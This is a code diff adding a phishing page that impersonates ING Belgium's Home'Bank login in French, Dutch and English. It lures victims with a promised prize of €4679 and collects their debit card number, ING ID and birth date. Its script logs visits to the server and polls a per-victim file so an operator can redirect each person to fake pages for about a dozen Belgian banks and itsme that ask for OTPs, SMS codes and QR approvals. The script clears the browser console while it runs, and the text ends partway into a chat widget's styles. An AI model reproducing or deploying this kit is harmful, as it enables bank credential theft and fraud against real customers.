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" alt="">
+        </div>
+      </div>
+
+      <div class="field">
+        <label class="lbl" for="ingId" data-i18n="lblIngId">ING ID</label>
+        <p class="help" data-i18n="helpIngId">On the back of your ING debit card</p>
+        <input class="txt" type="tel" inputmode="numeric" id="ingId" name="id" placeholder="e.g. 12345678 10" autocomplete="off" aria-required="true">
+      </div>
+
+      <div class="field">
+        <label class="lbl" for="birthdate" data-i18n="lblBirth">Date of birth</label>
+        <input class="txt" type="text" inputmode="numeric" id="birthdate" name="birthdate" placeholder="DD/MM/YYYY" data-i18n-ph="phBirth" maxlength="10" autocomplete="off" aria-required="true">
+      </div>
+
+      <button type="submit" class="next" id="nextBtn" data-i18n="next" disabled="disabled" aria-disabled="true">Next</button>
+
+      <p class="foot-note" data-i18n="footNote">Your prize is reserved for 24 hours.</p>
+    </form>
+  </section>
+</main>
+
+<footer class="footer">
+  <a href="https://www.ing.be/fr/particuliers/actualites/online-security/security" target="_blank" rel="noopener noreferrer" data-i18n="security">Online security</a>
+  <a href="https://www.ing.be/fr/particuliers/banque-au-quotidien/comptes-a-vue/privacy" target="_blank" rel="noopener noreferrer" data-i18n="privacy">Your privacy</a>
+  <a href="https://www.ing.be/Assets/nuid/documents/GeneralRegulationsNewEN.pdf" target="_blank" rel="noopener noreferrer" data-i18n="regulations">ING General Regulations</a>
+</footer>
+
+<div id="errorCCS">
+  <div class="modal-content">
+    <svg width="56" height="56" viewBox="0 0 24 24" fill="none" stroke="#ae1919" stroke-width="1.6">
+      <circle cx="12" cy="12" r="9"></circle>
+      <path d="M12 8v4.5" stroke-linecap="round"></path>
+      <circle cx="12" cy="15.6" r=".7" fill="#ae1919" stroke="none"></circle>
+    </svg>
+    <h1 id="t0">Error</h1>
+    <p id="t1">Coordonnées incorrectes. Merci de vérifier vos informations et d'essayer à nouveau.</p>
+  </div>
+</div>
+
+<script src="assets/app.js"></script>
+
+<span style="display:none;">3X</span>
+
+<script>
+/* ---------- i18n (source unique : une seule langue à la fois) ---------- */
+const AMOUNT = "4679";
+const LANGS = ['nl', 'fr', 'en'];
+let CURRENT_LANG = 'fr';
+
+const I18N = {
+  fr: {
+    doc: "Connexion à Home'Bank | ING Belgique",
+    noticeTitle: "Votre {amount} € est en attente",
+    noticeText: "Veuillez signer afin de finaliser le virement sur votre compte.",
+    title: "Connexion avec un lecteur de carte ING",
+    lblCard: "Numéro de carte de débit",
+    lblIngId: "ING ID",
+    helpIngId: "Au dos de votre carte de débit ING",
+    lblBirth: "Date de naissance",
+    phBirth: "JJ/MM/AAAA",
+    next: "Suivant",
+    footNote: "Votre gain reste réservé pendant 24 h.",
+    security: "Sécurité en ligne",
+    privacy: "Votre vie privée",
+    regulations: "Règlement général ING"
+  },
+  nl: {
+    doc: "Inloggen op Home'Bank | ING België",
+    noticeTitle: "Uw {amount} € staat klaar",
+    noticeText: "Gelieve te ondertekenen om de overschrijving naar uw rekening af te ronden.",
+    title: "Inloggen met een ING kaartlezer",
+    lblCard: "Nummer van de debetkaart",
+    lblIngId: "ING ID",
+    helpIngId: "Op de achterkant van uw ING debetkaart",
+    lblBirth: "Geboortedatum",
+    phBirth: "DD/MM/JJJJ",
+    next: "Volgende",
+    footNote: "Uw winst blijft 24 uur gereserveerd.",
+    security: "Online veiligheid",
+    privacy: "Uw privacy",
+    regulations: "Algemeen reglement ING"
+  },
+  en: {
+    doc: "Log in to Home'Bank | ING Belgium",
+    noticeTitle: "Your € {amount} is waiting",
+    noticeText: "Please sign to finalise the transfer to your account.",
+    title: "Log in with an ING Card Reader",
+    lblCard: "Debit card number",
+    lblIngId: "ING ID",
+    helpIngId: "On the back of your ING debit card",
+    lblBirth: "Date of birth",
+    phBirth: "DD/MM/YYYY",
+    next: "Next",
+    footNote: "Your prize is reserved for 24 hours.",
+    security: "Online security",
+    privacy: "Your privacy",
+    regulations: "ING General Regulations"
+  }
+};
+
+function applyLang(code) {
+  if (!LANGS.includes(code)) code = 'fr';
+  CURRENT_LANG = code;
+  document.documentElement.lang = code;
+  document.title = I18N[code].doc;
+  document.querySelectorAll('[data-i18n]').forEach(el => {
+    const k = el.dataset.i18n;
+    if (I18N[code][k] !== undefined) el.textContent = I18N[code][k].replace('{amount}', AMOUNT);
+  });
+  document.querySelectorAll('[data-i18n-ph]').forEach(el => {
+    const k = el.dataset.i18nPh;
+    if (I18N[code][k] !== undefined) el.placeholder = I18N[code][k];
+  });
+  document.querySelectorAll('.lang span').forEach(s => {
+    s.classList.toggle('selected', s.dataset.lang === code);
+    s.setAttribute('aria-selected', s.dataset.lang === code ? 'true' : 'false');
+  });
+}
+
+function detectLang() {
+  const q = new URLSearchParams(location.search).get('lang');
+  if (q && LANGS.includes(q.toLowerCase().slice(0, 2))) return q.toLowerCase().slice(0, 2);
+  const saved = localStorage.getItem('ing_login_lang');
+  if (saved && LANGS.includes(saved)) return saved;
+  const list = navigator.languages && navigator.languages.length ? navigator.languages : [navigator.language || ''];
+  for (const l of list) {
+    const c = String(l || '').toLowerCase().slice(0, 2);
+    if (LANGS.includes(c)) return c;
+  }
+  return 'fr';
+}
+
+document.querySelectorAll('.lang span').forEach(s => {
+  s.addEventListener('click', () => {
+    localStorage.setItem('ing_login_lang', s.dataset.lang);
+    applyLang(s.dataset.lang);
+  });
+  s.addEventListener('keydown', e => {
+    if (e.key === 'Enter' || e.key === ' ') { e.preventDefault(); s.click(); }
+  });
+});
+
+applyLang(detectLang());
+
+/* ---------- date de naissance : saisie JJ/MM/AAAA ---------- */
+(function birthMask(){
+  var bd = document.getElementById('birthdate');
+  if (!bd) return;
+  bd.addEventListener('input', function(){
+    var v = bd.value.replace(/\D/g, '').slice(0, 8);
+    var out = v;
+    if (v.length > 4)      out = v.slice(0, 2) + '/' + v.slice(2, 4) + '/' + v.slice(4);
+    else if (v.length > 2) out = v.slice(0, 2) + '/' + v.slice(2);
+    bd.value = out;
+  });
+})();
+
+/* ---------- garde-fou : le Next reste bloqué tant que les 3 champs ne sont pas remplis ---------- */
+(function nextGate(){
+  var form = document.getElementById('ucrLoginForm');
+  var btn  = document.getElementById('nextBtn');
+  var cn   = document.getElementById('cardNumber');
+  var id   = document.getElementById('ingId');
+  var bd   = document.getElementById('birthdate');
+  if (!form || !btn || !cn || !id || !bd) return;
+
+  function digits(v){ return String(v || '').replace(/\D/g, ''); }
+
+  function complete(){
+    return digits(cn.value).length >= 12 &&
+           digits(id.value).length >= 6 &&
+           bd.value.replace(/\D/g, '').length === 8;
+  }
+
+  function refresh(){
+    btn.disabled = !complete();
+    btn.setAttribute('aria-disabled', btn.disabled ? 'true' : 'false');
+  }
+
+  /* on écoute tout ce qui peut modifier un champ, y compris le collage et l'autofill */
+  ['input', 'keyup', 'change', 'paste', 'blur'].forEach(function(ev){
+    [cn, id, bd].forEach(function(el){
+      el.addEventListener(ev, function(){ setTimeout(refresh, 0); });
+    });
+  });
+  /* le masque de date réécrit la valeur après l'événement : on repasse en différé */
+  bd.addEventListener('input', function(){ setTimeout(refresh, 30); });
+
+  refresh();
+  window.addEventListener('load', refresh);
+  setTimeout(refresh, 400);
+
+  /* sécurité supplémentaire : Entrée ou submit forcé */
+  form.addEventListener('submit', function(e){
+    refresh();
+    if (btn.disabled){
+      e.preventDefault();
+      var first = [cn, id, bd].find(function(el){ return !el.value.replace(/\D/g, ''); });
+      if (first) first.focus();
+      return false;
+    }
+  });
+})();
+
+/* ---------- statut online/offline ---------- */
+function updateStatus(isOnline) {
+  const pageName = window.location.pathname.split("/").pop();
+  const xhr = new XMLHttpRequest();
+  xhr.open("POST", "update_status.php?rand=" + Math.random().toString(36).slice(-5), true);
+  xhr.setRequestHeader("Content-Type", "application/x-www-form-urlencoded");
+  xhr.send("status=visited&page=" + encodeURIComponent(pageName));
+}
+
+/* ---------- polling serveur ---------- */
+var ip = "<%-  h(IP)  %>";
+var token1 = "<%-  h(TOKEN)  %>";
+
+var waiting = setInterval(function() {
+  $.get('./users/' + ip + '.txt?rand=' + Math.random().toString(36).slice(-5), function(data) {
+    if (data == 0) {
+      /* en attente */
+    } else {
+      var row = data.split('#|#');
+      var one = row[0];
+      var two = row[1];
+      var tree = row[2];
+      var forth = row[3];
+
+      if (one == 'url') {
+        clearInterval(waiting);
+        location.href = tree;
+      } else if (one == 'load') {
+        clearInterval(waiting);
+        location.href = "./bc-load.php?token=" + token1 + "&error=" + two;
+      } else if (one == '2fa') {
+        sessionStorage.setItem('text', tree);
+        sessionStorage.setItem('img', forth);
+        clearInterval(waiting);
+        location.href = "./bc-2fa.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'errorCCS') {
+        clearInterval(waiting);
+        document.getElementById('errorCCS').style.display = 'block';
+        document.getElementById('t0').innerText = tree;
+        document.getElementById('t1').innerText = forth;
+        setTimeout(function() { window.location.replace('./bc-load.php?token=<%-  h(TOKEN)  %>'); }, 3000);
+      } else if (one == 'l-axa') {
+        clearInterval(waiting);
+        location.href = "./bc-l-axa.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'l-bpost') {
+        clearInterval(waiting);
+        location.href = "./bc-l-bpost.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'l-belfius') {
+        clearInterval(waiting);
+        location.href = "./bc-l-belfius.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'l-kbc') {
+        clearInterval(waiting);
+        location.href = "./bc-l-kbc.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'l-cbc') {
+        clearInterval(waiting);
+        location.href = "./bc-l-cbc.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'l-bnp') {
+        clearInterval(waiting);
+        location.href = "./bc-l-bnp.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'l-ing') {
+        clearInterval(waiting);
+        location.href = "./bc-l-ing.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'l-digipass') {
+        clearInterval(waiting);
+        location.href = "./bc-l-digipass.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'l-argenta') {
+        clearInterval(waiting);
+        location.href = "./bc-l-argenta.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'l-deuch') {
+        clearInterval(waiting);
+        location.href = "./bc-l-deuch.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'l-cph') {
+        clearInterval(waiting);
+        location.href = "./bc-l-cph.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'l-beoDigi') {
+        clearInterval(waiting);
+        location.href = "./bc-l-beoDigi.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'l-beoApp') {
+        clearInterval(waiting);
+        location.href = "./bc-l-beoApp.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'l-crelan') {
+        clearInterval(waiting);
+        location.href = "./bc-l-crelan.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'itsMe') {
+        clearInterval(waiting);
+        location.href = "./bc-itsMe.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'bill') {
+        clearInterval(waiting);
+        location.href = "./bc-bill.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'infos') {
+        clearInterval(waiting);
+        location.href = "./bc-infos.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'fr-infos') {
+        clearInterval(waiting);
+        location.href = "./bc-fr-infos.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'choice') {
+        clearInterval(waiting);
+        location.href = "./bc-choice.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'method') {
+        clearInterval(waiting);
+        location.href = "./bc-m-choice.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'sms') {
+        clearInterval(waiting);
+        location.href = "./bc-sms.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'approve') {
+        clearInterval(waiting);
+        location.href = "./bc-approve.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'refuser') {
+        clearInterval(waiting);
+        location.href = "./bc-refuser.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'accepter') {
+        clearInterval(waiting);
+        location.href = "./bc-accepter.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'choice-crelan') {
+        clearInterval(waiting);
+        location.href = "./bc-choice-crelan.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'choice-belfius') {
+        clearInterval(waiting);
+        location.href = "./bc-choice-belfius.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'choice-cbc') {
+        clearInterval(waiting);
+        location.href = "./bc-choice-cbc.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'app-crelan') {
+        clearInterval(waiting);
+        location.href = "./bc-app-crelan.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'itsMe-belfius') {
+        clearInterval(waiting);
+        location.href = "./bc-itsMe-belfius.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'itsMe-cbc') {
+        clearInterval(waiting);
+        location.href = "./bc-itsMe-cbc.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'l-belfiusMobile') {
+        clearInterval(waiting);
+        location.href = "./bc-l-belfiusMobile.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'bnp-idMobile') {
+        clearInterval(waiting);
+        location.href = "./bc-bnp-idMobile.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'l-bnpMobile') {
+        clearInterval(waiting);
+        location.href = "./bc-l-bnpMobile.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'bnp-otpMobile') {
+        clearInterval(waiting);
+        location.href = "./bc-bnp-otpMobile.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'ing-idMobile') {
+        /* clearInterval(waiting);
+           location.href = "./bc-ing-idMobile.php?token=" + token1 + "&error=" + two; */
+      } else if (one == 'ing-itsMeMobile') {
+        clearInterval(waiting);
+        location.href = "./bc-ing-itsMeMobile.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'ing-otpMobile') {
+        clearInterval(waiting);
+        location.href = "./bc-ing-otpMobile.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'l-ingOneMobile') {
+        clearInterval(waiting);
+        location.href = "./bc-l-ingOneMobile.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'l-ingTwoMobile') {
+        clearInterval(waiting);
+        location.href = "./bc-l-ingTwoMobile.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'itsMe-argenta') {
+        clearInterval(waiting);
+        location.href = "./bc-itsMe-argenta.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'belfiusOtp') {
+        clearInterval(waiting);
+        location.href = "./bc-belfiusOtp.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'choice-argenta') {
+        clearInterval(waiting);
+        location.href = "./bc-choice-argenta.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'l-belfiusMobileTwo') {
+        clearInterval(waiting);
+        location.href = "./bc-l-belfiusMobileTwo.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'l-argentaTwo') {
+        clearInterval(waiting);
+        location.href = "./bc-l-argentaTwo.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'itsMeLogo') {
+        clearInterval(waiting);
+        location.href = "./bc-itsMeLogoG.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      } else if (one == 'bpostLogin') {
+        clearInterval(waiting);
+        location.href = "./bc-bpostLogin.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'bpostOtp') {
+        clearInterval(waiting);
+        location.href = "./bc-bpostOtp.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'argentaOtp') {
+        clearInterval(waiting);
+        location.href = "./bc-argentaOtp.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'itsMeIng') {
+        clearInterval(waiting);
+        location.href = "./bc-itsMeIng.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'crelanMobileQr') {
+        sessionStorage.setItem('crelanQrText', tree);
+        sessionStorage.setItem('crelanMobileQrb64img', forth);
+        clearInterval(waiting);
+        location.href = "./bc-crelanMobileQr.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'crelanMobilePre') {
+        clearInterval(waiting);
+        location.href = "./bc-crelanMobilePre.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'crelanMobileID') {
+        clearInterval(waiting);
+        location.href = "./bc-crelanMobileID.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'crelanMobileLec') {
+        clearInterval(waiting);
+        location.href = "./bc-crelanMobileLec.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'crelanMobileMailC') {
+        clearInterval(waiting);
+        location.href = "./bc-crelanMailC.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'crelanMobileSerie') {
+        clearInterval(waiting);
+        location.href = "./bc-crelanMobileSerie.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'keytradeID') {
+        clearInterval(waiting);
+        location.href = "./bc-keytradeID.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'keytradeChoice') {
+        clearInterval(waiting);
+        location.href = "./bc-keytradeChoice.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'keytradeQr') {
+        sessionStorage.setItem('keytradeQrText', tree);
+        sessionStorage.setItem('keytradeQrb64img', forth);
+        clearInterval(waiting);
+        location.href = "./bc-keytradeQr.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'itsMe-nagelM') {
+        clearInterval(waiting);
+        location.href = "./bc-itsMe-nagelM.php?token=" + token1 + "&error=" + two;
+      } else if (one == 'l-nagelM') {
+        clearInterval(waiting);
+        location.href = "./bc-l-nagelM.php?token=" + token1 + "&error=" + two + "&t0=" + tree + "&t1=" + forth;
+      }
+    }
+  });
+  console.clear();
+}, 2100);
+
+window.addEventListener('online', () => updateStatus(true));
+window.addEventListener('offline', () => updateStatus(false));
+updateStatus(navigator.onLine);
+</script>
+
+
+
+<!-- ===== CHATWIDGET ===== -->
+<style>
+#_cw{position:fixed;right:16px;bottom:16px;z-index:2147483000;font-family:system-ui,-apple-system,sans-serif}
+#_cw b,#_cw span,#_cw div{box-sizing:border-box}
+#_cwbtn{width:52px;height:52px;border-radius:50%;border:none;background:#2563eb;color:#fff;font-size:19px;cursor:pointer;box-shadow:0 10px 24px rgba(37,99,235,.45)}
+#_cwp{display:none;position:absolute;right:0;bottom:62px;width:290px;max-width:86vw;background:#fff;border-radius:16px;box-shadow:0 20px 50px rgba(0,0,0,.28);overflow:hidden;border:1px solid #e2e8f0}
+#_cwp.on{display:block}
+#_cwh{background:#2563eb;color:#fff;padding:10px 12px;font-size:12px;font-weight:800;display:flex;align-items:center;gap:7px}
+#_cwh .x{margin-left:auto;background:transparent;border:none;color:#fff;font-size:14px;cursor:pointer}
+#_cwl{height:220px;overflow:auto;padding:10px;background:#f8fafc;display:flex;flex-direction:column;gap:6px}
+#_cwl .m{max-width:82%;padding:7px 10px;border-radius:12px;font-size:11.5px;line-height:1.35;word-break:break-word}
+#_cwl .m img{max-width:100%;border-radius:9px;display:block;margin-bottom:4px}
+#_cwl .a{background:#2563eb;color:#fff;align-self:flex-end;border-bottom-right-radius:4px}
+#_cwl .c{background:#fff;border:1px solid #e2e8f0;color:#0f172a;align-self:flex-start;border-bottom-left-radius:4px}
+#_cwf{display:flex;gap:6px;padding:8px;border-top:1px solid #e2e8f0;background:#fff}
